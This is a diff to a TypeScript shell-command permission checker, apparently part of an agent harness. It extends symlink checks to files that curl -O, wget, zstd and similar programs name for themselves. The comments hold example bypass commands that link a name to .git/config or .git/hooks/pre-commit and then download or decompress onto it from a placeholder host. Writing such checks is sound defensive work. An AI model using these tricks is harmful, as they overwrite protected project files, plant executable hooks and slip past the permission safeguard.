@@ -7940,6 +7940,8 @@ export function placedReads(where: Located, scope: Scope, judgeAt: (dir: string,
 // kernel walks it), what a program reads that its words do not name (`grep -r`, `tar -C`), a link
 // a program other than ln, cp or mv makes (`tar x`, `git checkout`), and a link inside a
 // directory that cp or mv copies or moves whole.
+// A name a writer makes for itself (writesOf and secondNames: curl `-O`'s, wget's, a
+// decompression's, a backup's) is walked as a redirect's target is.
 // `protectedAt` (council round 1): where a written word or a redirect leads through a link the
 // call makes, a protected place there (`ln -s .git/hooks/post-checkout h && echo x > h`) asks,
 // as writeProblem asks for one the tree holds now.
@@ -8089,6 +8091,29 @@ export function linkedReads(where: Located, scope: Scope, judgeAt: (dir: string,
           const v = fileVerdict("edit", led, scope);
           if (v.action === "ask" || v.action === "deny") add(`a redirect to ${t}, which leads to ${led}: ${v.reason}`);
           else if (v.action === "classify") classify(`a redirect to ${t}, which leads to ${led}: ${v.reason}`);
+        }
+      }
+    }
+  }
+  // (Council project review 10, round 32, Opus: a name a writer makes for itself, not among its
+  // words, the same way: curl `-O`'s and wget's from the URL, a decompression's with `.zst`
+  // dropped. `ln -s .git/config c && curl -O https://h/c` writes the project's config, and
+  // `ln -s .git/hooks/pre-commit p && zstd -d p.zst` its hook, executable as `p.zst` is.)
+  // (secondNames: what a compressor writes in place and a backup's name, as decide.ts reads them.)
+  const derived = writesOf(where.cmds, undefined, () => true).writes;
+  for (const { own, dirs, cmd } of read) {
+    const words = new Set(own);
+    const by = path.basename(own[0] ?? "");
+    const names = [...derived.filter((w) => w.cmd === cmd && w.by !== ">" && !w.dir).map((w) => w.word), ...secondNames(cmd, derived, () => undefined).names];
+    for (const name of new Set(names)) {
+      if (words.has(name) || name.length > ATTACHED_MAX) continue;
+      for (const dir of dirs) {
+        for (const led of writesTo(name, dir, made)) {
+          const held = protectedAt?.(led);
+          if (held) add(`${by} writes ${name}, a name of its own, which leads to ${led}: ${held}`);
+          const v = fileVerdict("edit", led, scope);
+          if (v.action === "ask" || v.action === "deny") add(`${by} writes ${name}, a name of its own, which leads to ${led}: ${v.reason}`);
+          else if (v.action === "classify") classify(`${by} writes ${name}, a name of its own, which leads to ${led}: ${v.reason}`);
         }
       }
     }
